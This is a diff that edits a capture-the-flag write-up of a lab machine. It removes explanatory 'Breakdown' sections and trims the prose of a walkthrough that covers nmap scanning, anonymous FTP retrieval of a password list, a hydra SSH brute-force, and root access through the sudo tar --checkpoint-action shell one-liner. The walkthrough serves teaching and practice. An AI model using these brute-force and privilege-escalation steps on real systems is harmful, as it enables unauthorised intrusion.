@@ -4,13 +4,11 @@
 
 Access via: `10.114.132.30`
 
-### Deploy the machine.
-
-**Answer:** `No answer needed`
-
 ### Find open ports on the machine
 
-My own Kali VM's VPN connection turned out to be broken: a full port scan reported the host as down, and after redeploying the machine to rule out a damaged target, a full-port scan over the same VPN link ran so slowly its ETC kept climbing rather than counting down. Switching to the AttackBox, which sits in the same cloud network as the target and skips the VPN hop, resolved it immediately: a full TCP port scan completed in under a minute.
+My own Kali VM's VPN connection turned out to be broken: a full port scan reported the host as down, and after redeploying the machine to rule out a damaged target, a full-port scan over the same VPN link ran so slowly its ETC kept climbing rather than counting down. 
+
+Switching to the AttackBox, which sits in the same cloud network as the target and skips the VPN hop, resolved it immediately: a full TCP port scan completed in under a minute.
 
 ```shell
 root@ip-10-114-114-81:~# nmap 10.114.132.30 -p-   
@@ -69,12 +67,6 @@ Service detection performed. Please report any incorrect results at https://nmap
 Nmap done: 1 IP address (1 host up) scanned in 12.24 seconds
 ```
 
-**Breakdown:**
-
-- `nmap 10.114.132.30 -p21,22,80` restricts the scan to the three open ports
-- `-sV` probes each port for service and version information
-- `-sC` runs nmap's default script set, which here includes `ftp-syst` and `ftp-anon` against the FTP service
-
 This confirmed `vsftpd 3.0.5` on port 21 with anonymous login allowed, `OpenSSH 8.2p1` on port 22, and `Apache httpd 2.4.41` on port 80.
 
 **Answer:** `No answer needed`
@@ -120,11 +112,6 @@ local: task.txt remote: task.txt
 226 Transfer complete.
 68 bytes received in 00:00 (101.69 KiB/s)
 ```
-
-**Breakdown:**
-
-- `ls` lists the current directory, returning two files, `locks.txt` and `task.txt`, after an initial `550 Permission denied.` from a passive-mode attempt that fell back successfully to active mode
-- `get locks.txt` and `get task.txt` each download the named file to the local machine
 
 I read the task list.
 
@@ -176,7 +163,7 @@ r3ddr@g0N
 ReDSynd1ca7e
 ```
 
-This is a list of candidate passwords, not usernames, so it pairs with the username `lin` found in `task.txt`. Of the three services found open (FTP, SSH, HTTP), SSH is the one that takes a username and password pair directly for a brute-force attempt in the way this wordlist is shaped.
+This seems to be a list of candidate passwords, which could be used to enumerate against the username `lin` found in `task.txt`. 
 
 **Answer:** `ssh`
 
@@ -201,14 +188,7 @@ Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-11-03 18:40:
 Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-11-03 18:40:46
 ```
 
-**Breakdown:**
-
-- `hydra` runs the tool
-- `-l lin` sets the fixed username to attack, taken from `task.txt`
-- `-P locks.txt` points to the password wordlist, the downloaded `locks.txt`
-- `ssh://10.114.132.30` targets the SSH service on the given host
-
-Hydra found a match: `login: lin password: —REDACTED—`.
+Hydra found a match: `lin:—REDACTED—`.
 
 **Answer:** `—REDACTED—`
 
@@ -218,40 +198,8 @@ I logged in over SSH with the cracked credentials.
 
 ```shell
 root@ip-10-114-114-81:~# ssh lin@10.114.132.30
-
-The authenticity of host '10.114.132.30 (10.114.132.30)' can't be established.
-ED25519 key fingerprint is SHA256:Zl4ArWpgd4aWsXH5YF9y45aPxoNzHFWZ12heRAogeDg.
-This key is not known by any other names.
-Are you sure you want to continue connecting (yes/no/[fingerprint])? yes
-Warning: Permanently added '10.114.132.30' (ED25519) to the list of known hosts.
-lin@10.114.132.30's password: 
-Welcome to Ubuntu 20.04.6 LTS (GNU/Linux 5.15.0-139-generic x86_64)
-
- * Documentation:  https://help.ubuntu.com
- * Management:     https://landscape.canonical.com
- * Support:        https://ubuntu.com/pro
-
-Expanded Security Maintenance for Infrastructure is not enabled.
-
-0 updates can be applied immediately.
-
-Enable ESM Infra to receive additional future security updates.
-See https://ubuntu.com/esm or run: sudo pro status
-
-
-The list of available updates is more than a week old.
-To check for new updates run: sudo apt update
-Failed to connect to https://changelogs.ubuntu.com/meta-release-lts. Check your Internet connection or proxy settings
-
-Your Hardware Enablement Stack (HWE) is supported until April 2025.
-Last login: Mon Aug 11 12:32:35 2025 from 10.23.8.228
+—SNIP—
 ```
-
-**Breakdown:**
-
-- `ssh lin@10.114.132.30` connects to the target over SSH as the user `lin`
-- `yes` accepts the host key on first connection
-- `—REDACTED—` (the cracked password) is entered when prompted
 
 Login succeeded, landing at a shell prompt as `lin`. I found and read the user flag.
 
@@ -263,11 +211,6 @@ lin@ip-10-114-132-30:~/Desktop$ cat user.txt
 
 —REDACTED—
 ```
-
-**Breakdown:**
-
-- `ls` lists the current directory, showing `user.txt`
-- `cat user.txt` prints its contents, the flag itself
 
 **Answer:** `—REDACTED—`
 
@@ -287,13 +230,11 @@ User lin may run the following commands on ip-10-114-132-30:
     (root) /bin/tar
 ```
 
-**Breakdown:**
-
-- `sudo -l` lists the commands the current user is permitted to run with `sudo`
-
-Confirmed: `lin` can run `/bin/tar` as root with no password restriction beyond the sudo prompt itself. `tar` supports a `--checkpoint-action` option that can execute an arbitrary command during its own run, which is exploitable to get a shell when `tar` itself runs as root. I got the one-liner for this from GTFOBins, which documents exactly this sudo-shell technique for `tar`.
+`lin` can run `/bin/tar` as root with no password restriction beyond the sudo prompt itself. I consulted GTFOBins on whether this could be abused for privilege escalation. 
 
 ![GTFOBins page for tar shows the sudo shell command using --checkpoint-action to exec /bin/sh.](./img/bounty-hacker-gtfobins-tar-sudo-shell.png)
+
+Indeed it could. 
 
 ```shell
 lin@ip-10-114-132-30:~/Desktop$ sudo tar cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh
@@ -321,11 +262,6 @@ root
 
 /root/root.txt
 ```
-
-**Breakdown:**
-
-- `find / -type f -name root.txt` searches the whole filesystem for a file named `root.txt`
-- `2>/dev/null` discards error output, such as "permission denied" messages from directories the search can't read
 
 ```shell
 # cat /root/root.txt
